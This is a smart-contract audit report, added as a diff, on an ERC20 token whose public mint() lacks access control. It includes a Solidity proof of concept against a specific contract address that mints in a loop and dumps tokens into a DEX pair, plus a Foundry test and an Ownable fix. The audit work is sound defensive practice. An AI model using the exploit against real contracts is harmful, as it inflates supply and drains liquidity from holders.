@@ -1,0 +1,83 @@
+# Access Control Audit Analysis
+
+## Context Analysis
+
+The contract is an ERC20 token (`Token` / "UERII") with 6 decimals. It pre-mints `100000000000000000` (100,000,000,000.000000 = 100 billion tokens) to the deployer at construction. The contract also exposes a public `mint()` function.
+
+In ERC20 token contracts, minting functions are sensitive operations because they directly increase token supply and credit balances. Such functions should always be restricted to authorized accounts (typically owner / minter role) to prevent supply inflation, otherwise any user can mint tokens at will, completely destroying the token's economic value and rendering it worthless.
+
+## Vulnerability Found
+
+### 1. Function `mint()` — Missing Access Control
+
+**Location:** `Token.sol` (and `MainContractFlattened.sol`) — Token contract:
+```solidity
+function mint() public returns (bool) {
+    _mint( msg.sender, 100000000000000000 );
+    return true;
+}
+```
+
+**Reason:**
+The `mint()` function is declared `public` and has **no access control modifier** (no `onlyOwner`, no role check, no caller restriction). Any external address can call this function and credit themselves with `100000000000000000` tokens (100 billion tokens given 6 decimals) per call. There is also no cap, no cool-down, and no global supply limit, so the function can be invoked repeatedly (and even by smart contracts in a loop in a single tx) to inflate the supply arbitrarily.
+
+This completely breaks:
+- Token scarcity / value
+- Holder balances' relative ownership
+- Any protocol that uses this token as collateral or for pricing
+
+### Proof of Concept
+
+```solidity
+// Attacker contract or EOA
+Token token = Token(0x418c24191aE947A78c99fdC0e45A1F96afB254bE);
+
+// Step 1: Attacker calls mint() — succeeds with no restriction
+token.mint();
+// Attacker balance = 100,000,000,000.000000 UERII
+
+// Step 2: Repeat in a loop to mint unlimited supply
+for (uint i = 0; i < 1000; i++) {
+    token.mint();
+}
+// Attacker now holds 100 trillion UERII
+
+// Step 3: Attacker dumps tokens on DEXes / drains liquidity pools
+token.transfer(uniswapPair, token.balanceOf(address(this)));
+```
+
+A simple Foundry test would confirm:
+```solidity
+function testAnyoneCanMint() public {
+    address attacker = address(0xBEEF);
+    vm.prank(attacker);
+    token.mint();
+    assertEq(token.balanceOf(attacker), 100000000000000000); // passes
+}
+```
+
+### Recommended Fix
+
+Add an Ownable pattern (or equivalent role) and restrict the function:
+
+```solidity
+import "@openzeppelin/contracts/access/Ownable.sol";
+
+contract Token is ERC20, Ownable {
+    // ...
+    function mint() public onlyOwner returns (bool) {
+        _mint(msg.sender, 100000000000000000);
+        return true;
+    }
+}
+```
+
+Or, if minting is meant to be permissionless (e.g., faucet/test token), it should be explicitly documented and ideally rate-limited per address to prevent spam minting.
+
+## Summary
+
+| # | Function | Location | Severity | Issue |
+|---|----------|----------|----------|-------|
+| 1 | `mint()` | `Token.sol` (Token contract, the function with `_mint(msg.sender, 1e17)`) | **Critical** | Public mint with no access control → unlimited supply inflation by any address |
+
+This is the only access-control vulnerability in the provided code. All other state-modifying functions (`_mint`, `_burn`, `_approve`, `_transfer`) are `internal` and only invoked from properly-scoped public ERC20 functions (`transfer`, `approve`, `transferFrom`) which correctly key on `_msgSender()`.
